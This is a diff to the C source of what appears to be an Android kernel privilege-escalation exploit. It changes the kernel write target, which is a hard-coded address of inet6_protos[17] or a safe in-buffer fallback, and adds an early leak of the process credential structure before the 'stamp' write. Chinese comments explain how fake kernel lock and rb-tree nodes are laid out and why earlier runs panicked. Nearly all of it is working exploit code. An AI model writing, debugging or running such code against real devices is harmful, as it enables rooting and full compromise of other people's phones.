@@ -2809,7 +2809,9 @@ static void stamp_waiter(void)
              */
             uint64_t _lk2 = _bufa + 0x28UL;
             uint64_t _proto = _bufa + 0xC8UL;
-            uint64_t _tgt = 0xffffff800ac2df48ULL + 17ULL * 8ULL;   /* &inet6_protos[17] */
+            uint64_t _tgt = getenv("G12_SAFE_DEFAULT")
+                ? (_bufa + 0xE0UL)                                   /* ★A674: 安全默认靶（页内） */
+                : (0xffffff800ac2df48ULL + 17ULL * 8ULL);             /* &inet6_protos[17]（不可写段！） */
             *(uint64_t *)(buf + 0x28) = 0;      /* wait_lock（低32位=0 ⇒ trylock 成功） */
             /* ★A608: requeue 的 rb_link_node 会把 parent 当非空用（KP2040 fault=0x8 = [0+8]）。
              * 给 waiters.rb_node 放一个页内合法假节点（buf+0x50，位于锁与 waiter 之间的空白区）：
@@ -4029,6 +4031,14 @@ static int run_stage(uint64_t pc, uint64_t right)
         const char *pf = (_gf && _gf[0]) ? _gf : "/data/local/tmp/gl_go";
         int f = open(pf, O_WRONLY|O_CREAT|O_TRUNC, 0644);
         if (f >= 0) { if (write(f, "1", 1) > 0) fsync(f); close(f); }
+    }
+    /* ★A674: cred 泄漏必须发生在**盖章之前** —— 否则盖章时 g_my_cred==0，
+     * LEAFZERO 分支不匹配、落到默认靶(in et6_protos，不可写段) ⇒ 写入即 panic。
+     * 这正是"LEAF_X8 后进程立刻死"和"leafzero 从不执行"的共同原因。*/
+    if (getenv("G12_LEAK_X8_EARLY")) {
+        uint64_t _c0 = leak_cred_x8();
+        { char _m[112]; snprintf(_m, sizeof _m, "x8-early %s cred=%llx",
+              _c0 ? "ok" : "FAIL", (unsigned long long)_c0); mark(_m); }
     }
     meas_start();                    /* 2169: 只覆盖 stamp 这一次 syscall */
     g_stamp_go = 1; __sync_synchronize();
